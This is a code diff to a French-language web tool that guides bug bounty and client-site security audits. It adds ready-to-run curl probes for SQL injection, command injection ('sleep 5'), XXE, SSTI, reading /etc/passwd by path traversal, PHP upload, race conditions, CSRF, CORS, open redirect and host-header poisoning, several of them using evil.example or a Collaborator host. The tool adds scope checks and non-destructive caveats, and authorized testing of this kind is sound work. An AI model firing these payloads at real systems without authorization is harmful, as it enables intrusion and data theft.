@@ -52,8 +52,8 @@
 </head>
 <body>
 <div class="wrap">
-  <h1>🥋 Mode MANUEL guidé — tu exécutes, tu apprends <span style="font-size:12px;font-weight:700;background:#1f2937;color:#f59e0b;padding:3px 8px;border-radius:6px;vertical-align:middle">v2026-12-29h</span></h1>
-  <p style="margin:4px 0 0;font-size:12px;color:#9aa0b0">Badge attendu : <b>v2026-12-29h</b> (SYNC GitHub + Ctrl+Maj+R si besoin). NOUVEAU : <b>séparation nette des 2 modes</b> — en <b>Bug Bounty</b>, tout ce qui est « client » (Espace Audit, historique des audits, demandes clients, rapport payant, enregistrement WordPress) est MASQUÉ ; en <b>Site client</b>, le bug bounty est masqué. Plus de « devsource » qui traîne en bug bounty. Avant : <b>Bug Bounty = colle les RÈGLES du programme</b> (texte brut FR/EN, plus besoin de JSON). L'outil comprend seul les cibles, le hors-périmètre, les interdits (DoS, scan auto, phishing...) et les exigences (<b>VPN obligatoire</b>, User-Agent imposé, débit max). Gère les deux cas : programme avec scope OU programme sans scope mais avec des règles (adresses précises). + <b>note /100 calculée depuis les failles réelles</b> (fin du 3/100 incohérent). Avant : <b>re-tester un site remplace l'ancien audit</b> (score + failles mis à jour tout seul, plus de 5/100 périmé) + bouton <b>🔄 Réinitialiser cette fiche</b>. Avant : choix du mode en haut (<b>Site client</b> cache le Bug Bounty) ; bouton <b>🚀 Lancer l'audit expert Kali</b> (crée le job depuis l'assistant) ; bouton <b>✅ Finaliser</b> = rapport client (QR + paiement) + <b>dossier d'apprentissage</b> clair téléchargé (données perso étoilées, le brut reste en local). CORRIGÉ : une étape enregistrée côté serveur mais absente en local (ex. le mot de passe) revient maintenant au refresh (fusion local+serveur par commande, plus jamais écrasée). La bannière verte indique les étapes « ✅ fait » remises + la mémoire (local / serveur).</p>
+  <h1>🥋 Mode MANUEL guidé — tu exécutes, tu apprends <span style="font-size:12px;font-weight:700;background:#1f2937;color:#f59e0b;padding:3px 8px;border-radius:6px;vertical-align:middle">v2026-12-29i</span></h1>
+  <p style="margin:4px 0 0;font-size:12px;color:#9aa0b0">Badge attendu : <b>v2026-12-29i</b> (SYNC GitHub + Ctrl+Maj+R si besoin). NOUVEAU : <b>bug corrigé</b> (le bug bounty ne recharge plus le dernier scan d'un site client) + <b>route bug bounty complète</b> (SQLi, RCE, XXE, SSTI, LFI, upload, logique métier, CSRF, XSS, cache... rangés du plus payant au moins payant ; badge 🟢 LIBRE = non trouvé par d'autres). <b>Séparation nette des 2 modes</b> — en <b>Bug Bounty</b>, tout ce qui est « client » (Espace Audit, historique des audits, demandes clients, rapport payant, enregistrement WordPress) est MASQUÉ ; en <b>Site client</b>, le bug bounty est masqué. Plus de « devsource » qui traîne en bug bounty. Avant : <b>Bug Bounty = colle les RÈGLES du programme</b> (texte brut FR/EN, plus besoin de JSON). L'outil comprend seul les cibles, le hors-périmètre, les interdits (DoS, scan auto, phishing...) et les exigences (<b>VPN obligatoire</b>, User-Agent imposé, débit max). Gère les deux cas : programme avec scope OU programme sans scope mais avec des règles (adresses précises). + <b>note /100 calculée depuis les failles réelles</b> (fin du 3/100 incohérent). Avant : <b>re-tester un site remplace l'ancien audit</b> (score + failles mis à jour tout seul, plus de 5/100 périmé) + bouton <b>🔄 Réinitialiser cette fiche</b>. Avant : choix du mode en haut (<b>Site client</b> cache le Bug Bounty) ; bouton <b>🚀 Lancer l'audit expert Kali</b> (crée le job depuis l'assistant) ; bouton <b>✅ Finaliser</b> = rapport client (QR + paiement) + <b>dossier d'apprentissage</b> clair téléchargé (données perso étoilées, le brut reste en local). CORRIGÉ : une étape enregistrée côté serveur mais absente en local (ex. le mot de passe) revient maintenant au refresh (fusion local+serveur par commande, plus jamais écrasée). La bannière verte indique les étapes « ✅ fait » remises + la mémoire (local / serveur).</p>
   <div style="background:#0b0d13;border:1px solid #2a2c4e;border-radius:10px;padding:12px 14px;margin:8px 0 4px">
     <div style="font-weight:800;color:#E6A93C;margin-bottom:4px">Comment ça marche — 3 étapes</div>
     <div style="font-size:13px;color:#c7cdda;line-height:1.7">
@@ -67,8 +67,8 @@
   <div class="panel" id="modePanel" style="border:1px solid #E6A93C">
     <label style="display:block;font-weight:800;margin-bottom:6px">1. Que veux-tu auditer ?</label>
     <div class="row" style="gap:10px">
-      <button class="go" id="modeClientBtn" onclick="setMode('client')" style="flex:1 1 220px">🏢 Site client (audit déjà commencé)</button>
-      <button class="go" id="modeBBBtn" onclick="setMode('bb')" style="flex:1 1 220px;background:#7a1fa2">🎯 Bug Bounty (programme)</button>
+      <button class="go" id="modeClientBtn" onclick="setMode('client',true)" style="flex:1 1 220px">🏢 Site client (audit déjà commencé)</button>
+      <button class="go" id="modeBBBtn" onclick="setMode('bb',true)" style="flex:1 1 220px;background:#7a1fa2">🎯 Bug Bounty (programme)</button>
     </div>
     <p class="exp" id="modeHint" style="margin:8px 2px 0"></p>
   </div>
@@ -641,7 +641,7 @@ function gen(){
   var T=c.host, U=(/^\d+\.\d+\.\d+\.\d+$/.test(T)?('http://'+T):('https://'+T));
   var P=(document.getElementById('param').value.trim()||'id');
   AGT={U:U,T:T,P:P};
-  try{localStorage.setItem('ag_defi_cible',T);}catch(e){}
+  try{rememberCible(T);}catch(e){}
   // Filtre de scope : refuse une cible hors du mandat/programme chargé
   if(SCOPE && !scopeGate(T)) return;
   var pb=PB(U,T,P), order=['recon','disco','infra','rce','sqli','lfi','xss','idor','ssrf','upload','xxe','ssti','auth','leak'];
@@ -691,7 +691,7 @@ function genWordPress(){
   AG_REACHABLE=false; AG_WP_OFFERED=false;
   var T=c.host, U='https://'+T, P=(document.getElementById('param').value.trim()||'id');
   AGT={U:U,T:T,P:P};
-  try{localStorage.setItem('ag_defi_cible',T);}catch(e){}
+  try{rememberCible(T);}catch(e){}
   if(SCOPE && !scopeGate(T)) return;
   CATS.forEach(function(cat){ sel[cat.k]=(['recon','disco','auth','leak'].indexOf(cat.k)>-1); }); renderCats(); saveSel();
   var steps=WPB(U), i=0; PLAN=[];
@@ -719,23 +719,36 @@ function genWordPress(){
    GABARITS : tu colles tes 2 jetons + l'URL, tu juges le résultat, l'assistant bâtit le rapport. */
 function BBAPP(U,T,UA){
  var H=(UA||'BBC-YWH-Buggounty-<ton-pseudo>');
- // User-Agent COMPLET = vrai navigateur + identifiant du programme AJOUTÉ à la fin (jamais en remplacement → sinon l'anti-robot bloque direct).
+ // User-Agent COMPLET = vrai navigateur + identifiant du programme AJOUTE a la fin (jamais en remplacement -> sinon l'anti-robot bloque direct).
  var FULLUA='Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36 '+H;
  var EDGE=(T.indexOf('blablacar')>=0?('https://edge.'+T.replace(/^(www|m|auth|edge)\./,'')):U);
  return [
- {t:"⓪ Anti-robot ? (à vérifier EN PREMIER)", c:`curl -sSI -A "${FULLUA}" ${U}/`, e:"Lis la réponse : si tu vois <b>DataDome</b>, <b>cf-mitigated</b>, <b>_abck</b> (Akamai), <b>PerimeterX</b> ou « blocked », la cible a un anti-robot → les commandes <code>curl</code> seront bloquées, il faut tout faire dans le navigateur Burp, lentement. Colle → Analyser (l'assistant te prévient et te dit comment éviter le ban)."},
- {t:"① Empreinte + en-têtes (reconnaissance)", c:`curl -sSI -A "${FULLUA}" ${U}/`, e:"Serveur, techno, en-têtes de sécurité. <b>Seul = non qualifiant</b> (headers/cookies manquants ne paient pas), mais ça cadre la cible. Colle → Analyser."},
- {t:"② Fichiers de surface (robots / security.txt / sitemap)", c:`for f in robots.txt .well-known/security.txt sitemap.xml; do echo "===== /$f ====="; curl -s -A "${FULLUA}" "${U}/$f" | head -40; sleep 1; done`, e:"Repère des chemins d'API, un contact sécurité, des zones cachées. Colle → Analyser."},
- {t:"③ Cartographier l'API depuis les fichiers JS", c:`curl -s -A "${FULLUA}" ${U}/ | grep -oE 'src="[^"]+\\.js[^"]*"' | sed -E 's/^src="//;s/"$//' | sort -u | head -40 | while read J; do echo "-- $J"; done`, e:"Liste les bundles JS. Ouvre-les dans Burp pour en extraire les routes <code>/api/...</code> (c'est là que vivent les IDOR). Colle la liste → Analyser."},
- {t:"④ CORS — origine reflétée (QUALIFIANT si credentials)", c:`curl -s -I -A "${FULLUA}" -H "Origin: https://evil.example" ${EDGE}/ | grep -i "access-control-"`, e:"Si tu vois <code>Access-Control-Allow-Origin: https://evil.example</code> AVEC <code>Allow-Credentials: true</code> = <b>CORS exploitable</b> (vol de données cross-origin). Colle → Analyser (détecté auto)."},
- {t:"⑤ Redirection ouverte (Open Redirect) — endpoint ciblé", c:`# Les open redirects vivent sur le paramètre de redirection APRÈS connexion / SSO.\n# 1) Dans Burp, connecte-toi et repère la requête avec un paramètre type ?redirect= ?returnUrl= ?service= ?redirect_uri= ?next= ?back= ?goto=\n# 2) Mets ce chemin + ce paramètre dans URL ci-dessous (le reste est prêt). UNE requête ciblée, pas de scan (interdit).\nUA='${FULLUA}'\nURL='${U}/CHEMIN?PARAM='   # <- ex: ${U}/sso/login?service=\ncurl -s -o /dev/null -w "%{http_code} -> %{redirect_url}\\n" -A "$UA" "\${URL}https://evil.example"`, e:"Si la réponse redirige vers <b>evil.example</b> (301/302 + <code>Location: https://evil.example</code>) = <b>redirection ouverte</b>. Le vrai paramètre se repère en observant TA connexion dans Burp. ⚠️ Free interdit les scanners/boucles : un endpoint ciblé à la fois. Colle → Analyser (détecté auto)."},
- {t:"⑥ IDOR — GABARIT 2 comptes (LE plus payant)", c:`# 1) Crée 2 comptes de TEST (A et B). 2) Dans Burp, prends une ressource de A (ex: /api/v3/me, /bookings/123).\n# 3) Remplace les 3 valeurs ci-dessous, puis lance.\nUA='${FULLUA}'\nURL='${EDGE}/REMPLACE_PAR_UNE_RESSOURCE_DE_A'\nTOKEN_A='COLLE_LE_JETON_DU_COMPTE_A'\nTOKEN_B='COLLE_LE_JETON_DU_COMPTE_B'\necho "===== PROPRIÉTAIRE (compte A) ====="; curl -s -A "$UA" -H "Authorization: Bearer $TOKEN_A" "$URL" | head -40\necho; echo "===== AUTRE COMPTE (compte B) ====="; curl -s -A "$UA" -H "Authorization: Bearer $TOKEN_B" "$URL" | head -40`, e:"Si le <b>compte B voit les données privées du compte A</b> (même nom/email/trajet) = <b>IDOR confirmé</b>. Colle les 2 blocs → Analyser : si l'assistant ne tranche pas seul, va à <b>② Générer le rapport</b>, choisis <b>IDOR</b> et colle la preuve."},
- {t:"⑦ Auth / JWT — inspection du jeton", c:`# Colle ton JWT (3 parties séparées par des points) à la place de XXX\nprintf '%s' 'XXX' | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo`, e:"Regarde <code>alg</code>, <code>exp</code>, les rôles. Teste ensuite dans Burp : <code>alg:none</code>, jeton non expiré après déconnexion, rôle modifié. Un contournement = <b>Auth cassée</b> (qualifiant)."},
- {t:"⑧ SSRF — GABARIT (fonction qui va chercher une URL)", c:`# SSRF : sur une fonctionnalité qui récupère une URL (photo de profil par lien, import, webhook).\n# Remplace les 2 variables du haut, le reste est prêt.\nUA='${FULLUA}'\nCOLLAB='https://TON-ID.oastify.com'   # <- ton URL Burp Collaborator\nURL='${EDGE}/API_QUI_PREND_UNE_URL?image_url='   # <- l'endpoint + le paramètre d'URL trouvé à l'étape ③\ncurl -s -o /dev/null -w "%{http_code}\\n" -A "$UA" "\${URL}\${COLLAB}"`, e:"Un ping reçu sur ton Collaborator = <b>SSRF</b>. Note l'impact (accès réseau interne, métadonnées cloud). Colle la preuve → ② Générer le rapport, type SSRF."}
+ // ======= RECONNAISSANCE (cadre la cible, non qualifiant seul) =======
+ {t:"\u24ea Anti-robot ? (a verifier EN PREMIER)", c:`curl -sSI -A "${FULLUA}" ${U}/`, e:"Lis la reponse : si tu vois <b>DataDome</b>, <b>cf-mitigated</b>, <b>_abck</b> (Akamai), <b>PerimeterX</b> ou \u00ab blocked \u00bb, la cible a un anti-robot \u2192 les commandes <code>curl</code> seront bloquees, il faut tout faire dans le navigateur Burp, lentement. Colle \u2192 Analyser."},
+ {t:"\u2460 Empreinte + en-tetes (reconnaissance)", c:`curl -sSI -A "${FULLUA}" ${U}/`, e:"Serveur, techno, en-tetes de securite. <b>Seul = non qualifiant</b> (headers/cookies manquants ne paient pas), mais ca cadre la cible. Colle \u2192 Analyser."},
+ {t:"\u2461 Fichiers de surface (robots / security.txt / sitemap)", c:`for f in robots.txt .well-known/security.txt sitemap.xml; do echo "===== /$f ====="; curl -s -A "${FULLUA}" "${U}/$f" | head -40; sleep 1; done`, e:"Repere des chemins d'API, un contact securite, des zones cachees. Colle \u2192 Analyser."},
+ {t:"\u2462 Cartographier l'API depuis les fichiers JS", c:`curl -s -A "${FULLUA}" ${U}/ | grep -oE 'src="[^"]+\\.js[^"]*"' | sed -E 's/^src="//;s/"$//' | sort -u | head -40 | while read J; do echo "-- $J"; done`, e:"Liste les bundles JS. Ouvre-les dans Burp pour en extraire les routes <code>/api/...</code> (c'est la que vivent les IDOR / SSRF / SQLi). Colle la liste \u2192 Analyser."},
+
+ // ======= LES FAILLES QUI PAIENT (ordre = gain decroissant ; la couleur \ud83d\udfe2 LIBRE = non trouve par d'autres, vise en priorite) =======
+ {t:"\u2463 IDOR / BOLA : GABARIT 2 comptes (LE plus payant)", c:`# 1) Cree 2 comptes de TEST (A et B). 2) Dans Burp, prends une ressource de A (ex: /api/v3/me, /bookings/123).\n# 3) Remplace les 3 valeurs ci-dessous, puis lance.\nUA='${FULLUA}'\nURL='${EDGE}/UNE_RESSOURCE_DU_COMPTE_A'\nTOKEN_A='JETON_DU_COMPTE_A'\nTOKEN_B='JETON_DU_COMPTE_B'\necho "===== PROPRIETAIRE (compte A) ====="; curl -s -A "$UA" -H "Authorization: Bearer $TOKEN_A" "$URL" | head -40\necho; echo "===== AUTRE COMPTE (compte B) ====="; curl -s -A "$UA" -H "Authorization: Bearer $TOKEN_B" "$URL" | head -40`, e:"Si le <b>compte B voit les donnees privees du compte A</b> (meme nom/email/trajet) = <b>IDOR confirme</b> (CWE-639, tres paye). Colle les 2 blocs \u2192 Analyser, puis \u2461 Generer le rapport, type IDOR."},
+ {t:"\u2464 Auth / JWT : inspection du jeton", c:`# Colle ton JWT (3 parties separees par des points) a la place de XXX\nprintf '%s' 'XXX' | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo`, e:"Regarde <code>alg</code>, <code>exp</code>, les roles. Teste ensuite dans Burp : <code>alg:none</code>, jeton non expire apres deconnexion, role modifie. Un contournement = <b>Auth cassee</b> (CWE-287, qualifiant)."},
+ {t:"\u2465 SSRF : GABARIT (fonction qui va chercher une URL)", c:`# SSRF : sur une fonctionnalite qui recupere une URL (photo de profil par lien, import, webhook).\n# Remplace les 2 variables du haut, le reste est pret.\nUA='${FULLUA}'\nCOLLAB='https://TON-ID.oastify.com'   # <- ton URL Burp Collaborator\nURL='${EDGE}/API_QUI_PREND_UNE_URL?image_url='   # <- endpoint + parametre d'URL trouve a l'etape \u2462\ncurl -s -o /dev/null -w "%{http_code}\\n" -A "$UA" "\${URL}\${COLLAB}"`, e:"Un ping recu sur ton Collaborator = <b>SSRF</b> (CWE-918, tres paye : reseau interne, metadonnees cloud). Preuve \u2192 \u2461 Generer le rapport, type SSRF."},
+ {t:"\u2466 Injection SQL : sonde manuelle (1 parametre)", c:`# UNE sonde ciblee sur UN parametre (jamais sqlmap en masse : scanner interdit par la plupart des programmes).\nUA='${FULLUA}'\nURL='${EDGE}/CHEMIN?PARAM='   # <- un parametre qui semble aller en base (id, search, filtre)\necho "=== normal ==="; curl -s -A "$UA" "\${URL}1" | head -20\necho "=== avec ' (guillemet) ==="; curl -s -A "$UA" "\${URL}1%27" | head -20\necho "=== test logique 1=1 vs 1=2 ==="; curl -s -A "$UA" "\${URL}1%20AND%201=1" | wc -c; curl -s -A "$UA" "\${URL}1%20AND%201=2" | wc -c`, e:"Si le <code>'</code> provoque une <b>erreur SQL</b> (SQL syntax, ORA-, PG::), ou si <b>1=1 et 1=2 donnent des tailles differentes</b> = <b>SQLi probable</b> (CWE-89, paie tres bien). Colle \u2192 Analyser. \u26a0\ufe0f N'extrais JAMAIS de vraies donnees : prouve l'injection, pas le dump."},
+ {t:"\u2467 RCE / injection de commande : sonde temporelle", c:`# Sur un champ qui finit dans une commande systeme (ping, conversion, export, nom de fichier).\nUA='${FULLUA}'\nURL='${EDGE}/CHEMIN?PARAM='   # <- le parametre a tester\necho "=== reference (rapide) ==="; curl -s -o /dev/null -w "%{time_total}s\\n" -A "$UA" "\${URL}test"\necho "=== avec ;sleep 5 (doit mettre ~5s de plus si vulnerable) ==="; curl -s -o /dev/null -w "%{time_total}s\\n" -A "$UA" "\${URL}test%3Bsleep%205"`, e:"Si la 2e requete met <b>~5 secondes de plus</b>, la commande <code>sleep</code> a ete executee = <b>injection de commande / RCE</b> (CWE-77/78, le jackpot). Colle les 2 temps \u2192 Analyser. Non destructif : <code>sleep</code> ne casse rien."},
+ {t:"\u2468 XXE : si l'app accepte du XML", c:`# Repere dans Burp une requete dont le corps est du XML (SOAP, /api/xml, import, SAML).\n# Teste d'abord une entite LOCALE inoffensive (pas de fichier systeme reel au debut).\nUA='${FULLUA}'\nURL='${EDGE}/ENDPOINT_QUI_PREND_DU_XML'\ncurl -s -A "$UA" -H "Content-Type: application/xml" --data-binary $'<?xml version="1.0"?>\\n<!DOCTYPE r [<!ENTITY x "XXE-OK">]>\\n<r>&x;</r>' "$URL" | head -30`, e:"Si la reponse <b>affiche XXE-OK</b> (l'entite a ete interpretee), le parseur XML lit les entites externes = <b>XXE</b> (CWE-611 : lecture de fichiers, SSRF). Ensuite seulement, teste un fichier systeme. Colle \u2192 Analyser."},
+ {t:"\u2469 SSTI : template cote serveur", c:`# Sur un champ reaffiche par le serveur (nom, objet d'email, page perso, message d'erreur).\nUA='${FULLUA}'\nURL='${EDGE}/CHEMIN?PARAM='   # <- le parametre reaffiche\ncurl -s -A "$UA" "\${URL}\${IFS}" ; echo; echo "=== sonde {{7*7}} / \${7*7} ==="; curl -s -A "$UA" --data-urlencode "q={{7*7}}" "$URL" | grep -o '49' ; curl -s -A "$UA" --data-urlencode 'q=${7*7}' "$URL" | grep -o '49'`, e:"Si la reponse renvoie <b>49</b> (le serveur a calcule 7*7), c'est du <b>SSTI</b> (CWE-1336, mene souvent au RCE : enorme). Colle \u2192 Analyser."},
+ {t:"\u246a LFI / traversee de repertoire : parametre de fichier", c:`# Sur un parametre qui sert un fichier (?file= ?page= ?template= ?download=).\nUA='${FULLUA}'\nURL='${EDGE}/CHEMIN?PARAM='   # <- le parametre de fichier\ncurl -s -A "$UA" "\${URL}../../../../etc/passwd" | head -5\necho "=== variante encodee ==="; curl -s -A "$UA" "\${URL}..%2f..%2f..%2f..%2fetc%2fpasswd" | head -5`, e:"Si tu vois des lignes <code>root:x:0:0:</code> = <b>lecture de fichier serveur / traversee</b> (CWE-22). Colle \u2192 Analyser. Ne lis que <code>/etc/passwd</code> (preuve standard), pas de secrets."},
+ {t:"\u246b Upload de fichier : controle du type", c:`# Si l'app accepte un upload (photo, CV, justificatif). Teste UNE fois avec un faux .php renomme.\nUA='${FULLUA}'\nURL='${EDGE}/ENDPOINT_UPLOAD'\nprintf '%s' '<?php echo 123; ?>' > /tmp/t.php.jpg\ncurl -s -A "$UA" -F "file=@/tmp/t.php.jpg;type=image/jpeg" "$URL" | head -20`, e:"Regarde si l'app <b>accepte</b> le fichier et te renvoie une URL. Si tu peux ensuite l'ouvrir et qu'il <b>s'execute</b> (affiche 123), c'est un <b>upload dangereux</b> (CWE-434, mene au RCE). Colle la reponse \u2192 Analyser."},
+ {t:"\u246c Logique metier / race condition (le plus rare, bien paye)", c:`# Pas de commande magique : c'est du raisonnement. Exemple classique = depenser 2 fois le meme solde / coupon.\n# Rejoue 20 fois EN PARALLELE la requete sensible (achat, retrait, application de code promo) exportee de Burp.\nUA='${FULLUA}'\nURL='${EDGE}/ACTION_SENSIBLE'\nTOKEN='TON_JETON'\nfor i in $(seq 1 20); do curl -s -o /dev/null -w "%{http_code} " -A "$UA" -H "Authorization: Bearer $TOKEN" -X POST "$URL" & done; wait; echo`, e:"Si l'action passe <b>plus de fois que permis</b> (coupon utilise 5x, solde negatif) = <b>faille de logique / race condition</b> (CWE-840/841). Rarement trouve par les autres = <b>vise en priorite</b>. Decris le scenario \u2192 Analyser."},
+ {t:"\u246d CSRF : action sensible sans jeton anti-CSRF", c:`# Prends dans Burp une action qui change l'etat (changer email, mot de passe, virement).\nUA='${FULLUA}'\nURL='${EDGE}/ACTION_QUI_CHANGE_UN_ETAT'\nCOOKIE='COLLE_TON_COOKIE_DE_SESSION'\n# Rejoue SANS l'en-tete anti-CSRF ni le token du formulaire :\ncurl -s -o /dev/null -w "%{http_code}\\n" -A "$UA" -H "Cookie: $COOKIE" -X POST --data "email=attaquant@evil.example" "$URL"`, e:"Si l'action <b>reussit (200/302) sans jeton anti-CSRF</b>, un site tiers pourrait la declencher a l'insu de l'utilisateur = <b>CSRF</b> (CWE-352, qualifiant avec impact). Colle \u2192 Analyser."},
+ {t:"\u246e XSS : reflet d'un parametre", c:`# Cherche un parametre reaffiche TEL QUEL dans la page (recherche, message, filtre).\nUA='${FULLUA}'\nURL='${EDGE}/CHEMIN?PARAM='   # <- le parametre reaffiche\ncurl -s -A "$UA" "\${URL}agXSS123<u>x</u>" | grep -o 'agXSS123<u>x</u>'`, e:"Si la sortie contient <code>agXSS123&lt;u&gt;x&lt;/u&gt;</code> <b>NON echappe</b> (balise gardee telle quelle), le point est injectable = <b>XSS</b> (CWE-79). Confirme dans le navigateur avec une vraie charge. Colle \u2192 Analyser."},
+ {t:"\u246f CORS : origine refletee (QUALIFIANT si credentials)", c:`curl -s -I -A "${FULLUA}" -H "Origin: https://evil.example" ${EDGE}/ | grep -i "access-control-"`, e:"Si tu vois <code>Access-Control-Allow-Origin: https://evil.example</code> AVEC <code>Allow-Credentials: true</code> = <b>CORS exploitable</b> (CWE-942, vol de donnees cross-origin). Colle \u2192 Analyser."},
+ {t:"\u2470 Redirection ouverte (Open Redirect) : endpoint cible", c:`# Les open redirects vivent sur le parametre de redirection APRES connexion / SSO.\nUA='${FULLUA}'\nURL='${U}/CHEMIN?PARAM='   # <- ex: ${U}/sso/login?service=\ncurl -s -o /dev/null -w "%{http_code} -> %{redirect_url}\\n" -A "$UA" "\${URL}https://evil.example"`, e:"Si la reponse redirige vers <b>evil.example</b> (301/302 + <code>Location: https://evil.example</code>) = <b>redirection ouverte</b> (CWE-601). Colle \u2192 Analyser."},
+ {t:"\u2471 Empoisonnement de cache / Host header", c:`# Teste si un en-tete que tu controles ressort dans la page (et peut etre mis en cache pour les autres).\nUA='${FULLUA}'\nURL='${U}/'\ncurl -s -A "$UA" -H "X-Forwarded-Host: evil.example" "$URL" | grep -o 'evil.example' | head -1\necho "=== le lien de reset de mot de passe utilise-t-il le Host ? (teste sur /forgot) ==="`, e:"Si <b>evil.example</b> ressort dans la page (ou dans le lien de reset de mot de passe), c'est une <b>injection de Host / empoisonnement de cache</b> (CWE-644/640 : vol de compte). Colle \u2192 Analyser."}
 ];}
 /* Un clic sur une pastille de cible : remplit le champ et génère la route (0 saisie). */
 function bbPick(h){
-  var el=document.getElementById('cible'); if(el){ el.value=h; try{localStorage.setItem('ag_defi_cible',h);}catch(e){} }
+  var el=document.getElementById('cible'); if(el){ el.value=h; try{rememberCible(h);}catch(e){} }
   genBugBounty();
 }
 /* Prépare la reconnaissance de TOUT le scope en UNE commande : énumère les sous-domaines des
@@ -766,14 +779,14 @@ function genBugBounty(){
   LASTGEN=genBugBounty;
   AG_REACHABLE=false; AG_WP_OFFERED=false;
   var T=c.host, U=(/^\d+\.\d+\.\d+\.\d+$/.test(T)?('http://'+T):('https://'+T)), P=(document.getElementById('param').value.trim()||'id');
-  AGT={U:U,T:T,P:P}; try{localStorage.setItem('ag_defi_cible',T);}catch(e){}
+  AGT={U:U,T:T,P:P}; try{rememberCible(T);}catch(e){}
   if(SCOPE && !scopeGate(T)) return;
   // Démarrage PROPRE pour une nouvelle cible bug bounty : on repart de zéro (pas de faille héritée d'un autre site).
   FINDINGS=[]; var _rc=document.getElementById('reportCount'); if(_rc) _rc.textContent='';
   var UA=(SCOPE&&SCOPE.user_agent)?SCOPE.user_agent:'BBC-YWH-Buggounty-<ton-pseudo>';
   var steps=BBAPP(U,T,UA), i=0; PLAN=[];
   var warn=(UA.indexOf('<ton-pseudo>')>=0)?'<div class="verdict warn" style="margin:0 0 10px">⚠️ Ajoute <b>"user_agent"</b> dans ton scope (ex: <code>"user_agent":"BBC-YWH-Buggounty-Hakaliance"</code>) pour que les commandes portent l\'en-tête imposé par le programme.</div>':'';
-  var html=warn+'<div class="verdict ok" style="margin:0 0 10px">🎯 <b>Route Bug Bounty</b> (app / API moderne) sur <b>'+esc(U)+'</b>. Commandes NON destructives (GET), User-Agent <code>'+esc(UA)+'</code>, rythme lent. <b>Pas de scanner automatisé</b> (interdit par le programme). L\'argent est aux étapes ⑥ IDOR / ⑦ Auth / ⑧ SSRF — elles demandent tes 2 comptes de test.</div><div class="ph">🎯 Chasse Bug Bounty</div>';
+  var html=warn+'<div class="verdict ok" style="margin:0 0 10px">🎯 <b>Route Bug Bounty</b> (app / API moderne) sur <b>'+esc(U)+'</b>. Commandes NON destructives, User-Agent <code>'+esc(UA)+'</code>, rythme lent. <b>Pas de scanner automatisé</b> (interdit par le programme). La route teste <b>TOUT</b>, rangé du plus payant au moins payant. Les badges <b>🟢 LIBRE</b> (lance d\'abord « 🔎 Trouver les manques ») = failles que personne n\'a encore trouvées sur ce programme : <b>vise celles-là en priorité</b>. Chaque étape : commande prête → tu colles la sortie → <b>Analyser</b> consigne la réponse au rapport (et ouvre la suite si une faille sort).</div><div class="ph">🎯 Chasse Bug Bounty (tout testé, par priorité)</div>';
   steps.forEach(function(s){ var id='b'+(i++); var cmd=scopeThrottle(s.c); PLAN.push({phase:'Bug Bounty',titre:s.t,cmd:cmd});
     html+='<div class="step"><h3>'+esc(s.t)+'</h3><pre><button class="copy" onclick="cp(\''+id+'\',this)">📋 Copier</button><code id="'+id+'">'+esc(cmd)+'</code></pre><div class="exp">'+s.e+'</div>'+
       '<div class="analyse"><textarea class="res" id="res_'+id+'" placeholder="Colle ici la sortie de cette commande…"></textarea>'+
@@ -781,7 +794,8 @@ function genBugBounty(){
       '<div class="verdict" id="verd_'+id+'"></div></div></div>';
   });
   document.getElementById('steps').innerHTML=html;
-  try{ loadSiteState(AGT.T); }catch(e){}
+  // En bug bounty on NE charge PAS la fiche client du serveur (c'est ça qui ramenait le dernier scan d'un site client).
+  try{ if(AG_MODE!=='bb') loadSiteState(AGT.T); }catch(e){}
   try{ restoreState(AGT.T); }catch(e){}
   document.getElementById('rendpoint').value=U+'/'; document.getElementById('rparam').value=P; setv('rscope', T);
   fillSkeleton(true);
@@ -867,9 +881,16 @@ function bbRestore(){
 function bbColorRoute(){
   var st=window.__AG_GAP_STATUS; if(!st) return;
   var map=[
+    {re:/injection sql|sqli/i, key:'Injection SQL'},
+    {re:/RCE|injection de commande/i, key:'RCE / injection de commande'},
+    {re:/XXE/i, key:'XXE'},
+    {re:/LFI|travers/i, key:'LFI / lecture de fichier'},
+    {re:/logique m[ée]tier/i, key:'Logique métier'},
+    {re:/CSRF/i, key:'CSRF (avec impact)'},
+    {re:/XSS/i, key:'XSS'},
     {re:/CORS/i, key:'CORS (avec impact)'},
     {re:/redirection ouverte|open redirect/i, key:'Redirection ouverte'},
-    {re:/IDOR/i, key:'IDOR / accès objet non autorisé'},
+    {re:/IDOR|BOLA/i, key:'IDOR / accès objet non autorisé'},
     {re:/Auth|JWT/i, key:'Contournement d\'authentification'},
     {re:/SSRF/i, key:'SSRF'}
   ];
@@ -1026,10 +1047,21 @@ function addProof(){
 try{ window.addEventListener('load', function(){ pvLoad(); setTimeout(pvLoad,1200); }); }catch(_){}
 
 /* ===== Choix du mode (site client vs bug bounty) : cache la partie bug bounty si site client ===== */
-function setMode(m){
+function rememberCible(v){ try{ localStorage.setItem('ag_defi_cible',v); localStorage.setItem('ag_defi_cible_'+(window.AG_MODE||'client'),v); }catch(e){} }
+function setMode(m, userSwitch){
   m=(m==='bb')?'bb':'client';
+  var changed=(AG_MODE!==m);
   try{ localStorage.setItem('ag_defi_mode', m); }catch(_){}
-  AG_MODE=m;
+  AG_MODE=m; window.AG_MODE=m;
+  // Au clic sur un bouton de mode (ou changement) : repartir PROPRE, pour ne jamais trainer
+  // le dernier scan de l'autre mode (ex. un site client qui revenait en bug bounty).
+  if(userSwitch || changed){
+    try{ window.FINDINGS=[]; }catch(_){}
+    try{ var st=document.getElementById('steps'); if(st) st.innerHTML=''; }catch(_){}
+    try{ var ou=document.getElementById('out'); if(ou) ou.classList.add('hidden'); }catch(_){}
+    try{ var rc=document.getElementById('reportCount'); if(rc) rc.textContent=''; }catch(_){}
+    try{ var ci=document.getElementById('cible'); if(ci){ ci.value=localStorage.getItem('ag_defi_cible_'+m)||''; } }catch(_){}
+  }
   var show=function(id,on){ var e=document.getElementById(id); if(e) e.style.display=on?'':'none'; };
   var cb=document.getElementById('modeClientBtn'), bb=document.getElementById('modeBBBtn'), hint=document.getElementById('modeHint');
   var isBB=(m==='bb');
@@ -1242,7 +1274,7 @@ function genAuto(){
   LASTGEN=genAuto;
   AG_REACHABLE=false; AG_WP_OFFERED=false;
   var T=c.host, U=(/^\d+\.\d+\.\d+\.\d+$/.test(T)?('http://'+T):('https://'+T)), P=(document.getElementById('param').value.trim()||'id');
-  AGT={U:U,T:T,P:P}; try{localStorage.setItem('ag_defi_cible',T);}catch(e){}
